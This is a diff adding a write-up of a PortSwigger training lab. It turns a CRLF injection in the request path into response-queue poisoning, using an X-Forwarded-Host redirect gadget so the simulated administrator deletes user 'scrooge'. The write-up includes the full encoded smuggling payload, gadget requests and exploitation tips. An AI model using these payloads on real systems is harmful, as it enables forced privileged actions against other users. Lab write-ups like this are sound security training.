@@ -1,0 +1,96 @@
+---
+title: "Day 10: CRLF-powered desync"
+description: "12 Days of Swigmas Day 10: a PATH CRLF injection becomes response-queue poisoning through an X-Forwarded-Host redirect gadget, deleting the user scrooge with the administrator's session."
+date: "2026-12-24"
+published: true
+---
+
+# Day 10: CRLF-powered desync
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+**Skill:** `crlf-powered-desync`
+**Goal:** Delete the user `scrooge`
+**Solved instance:** `0a54007b03e8b8e486a2029800960014.h1-web-security-academy.net`
+
+## Outcome
+
+Solved by converting a `PATH` CRLF-injection primitive into a response-queue desync and using a same-site redirect gadget to make the simulated administrator's browser call `/admin/delete?username=scrooge` with its own authenticated cookie. The lab changed to Solved after 10 poison requests.
+
+## Finding summary
+
+| Field | Result |
+| --- | --- |
+| Injection point | `PATH` sink on `/post` (encoded CRLF in request target) |
+| Desync type | CRLF-powered request splitting / response-queue poisoning |
+| Redirect gadget | `GET /assets` with `X-Forwarded-Host` |
+| Protected action | `/admin/delete?username=scrooge` (requires administrator session) |
+| Final result | Administrator browser followed the same-origin `302` and deleted `scrooge` |
+
+## 1. Identify the CRLF injection
+
+The injected bytes are placed in the request target and decoded into an upstream header block. A minimal proof uses the `Expect` header:
+
+```text
+/post%20HTTP/1.1%0d%0aExpect%3a%20notright%0d%0aX%3a%20x?postId=1
+```
+
+The front end forwards the encoded path, and a downstream component decodes `%0d%0a` and parses the injected `Expect` header, producing a distinct `417 Expectation Failed`-style response. Burp's desync skill classified the same primitive as `PATH` / `Expect` with `THREE_DISTINCT_STATUSES` (`400`, `200`, `404`), confirming that the injected bytes affect backend request boundaries.
+
+## 2. Discover the redirect gadget
+
+`GET /assets` returns a `302` whose `Location` is constructed from `X-Forwarded-Host`:
+
+```http
+GET /assets HTTP/1.1
+Host: <LAB_HOST>
+X-Forwarded-Host: attacker.example
+```
+
+```http
+HTTP/1.1 302 Found
+Location: https://attacker.example/assets/
+```
+
+This allows an attacker to control the redirect host and prepend an arbitrary path or query before the fixed `/assets/` suffix by placing a `#` fragment marker:
+
+```http
+X-Forwarded-Host: <LAB_HOST>/admin/delete?username=scrooge#
+```
+
+```http
+Location: https://<LAB_HOST>/admin/delete?username=scrooge#/assets/
+```
+
+The fragment is handled by the browser and never sent in the HTTP request, so the server receives `/admin/delete?username=scrooge`.
+
+## 3. Exploit: response-queue poisoning
+
+The following request was sent repeatedly. It preserves the exact encoded boundary layout, `Content-Length: 150` on the smuggled request, and browser-sized outer headers so that the declared body length is satisfied.
+
+```http
+GET /post%20HTTP/1.1%0D%0AHost%3A%20<LAB_HOST>%0D%0AConnection%3A%20keep-alive%0D%0A%0D%0AGET%20/%61%73%73%65%74%73%20HTTP/1.1%0D%0AHost%3A%20<LAB_HOST>%0D%0AX-Forwarded-Host%3A%20<LAB_HOST>%2Fadmin%2Fdelete%3Fusername%3Dscrooge%23%0D%0A%43ontent-Length%3A%20150%0D%0AX%3A%20x%0D%0A%0D%0A%20HTTP/1.1 HTTP/1.1
+Host: <LAB_HOST>
+Cache-Control: max-age=0
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Connection: close
+```
+
+What happens:
+
+1. The front end treats this as one outer `GET` request.
+2. The downstream parser decodes `%0d%0a` and sees the outer `/post` request followed by a smuggled `GET /assets` request with `X-Forwarded-Host` pointing to the deletion URL and `Content-Length: 150`.
+3. The outer request typically returns `400 Missing parameter: postId`; that alone does not mean the exploit failed.
+4. The smuggled `/assets` request generates the attacker-controlled `302` response, which is left queued on the backend connection.
+5. When the simulated administrator's next request is assigned that connection, they receive the `302`, follow it on the same origin with their administrator cookie, and `/admin/delete?username=scrooge` executes.
+
+On the instance above, the response sequence was `400` for the first poison request, followed by `302` responses as queued replies were consumed. Checking the lab banner after 10 requests showed the lab solved.
+
+## Troubleshooting notes
+
+- Preserve `%0D%0A` encoding exactly. Decoding, re-encoding or normalizing the path removes the vulnerability.
+- Keep the double CRLF and trailing `%20HTTP/1.1`, since this is part of the proven request-boundary layout.
+- `Content-Length: 150` must be satisfied by browser-sized outer headers (or keep the original headers from Burp). Minimal command-line requests can leave the back end waiting for body bytes.
+- Verify the `/assets` gadget independently before poisoning: the expected `Location` must be `https://<LAB_HOST>/admin/delete?username=scrooge#/assets/`.
+- Repeat the poison request. Exploitation is timing-dependent because the administrator must be the next user assigned the poisoned backend connection.
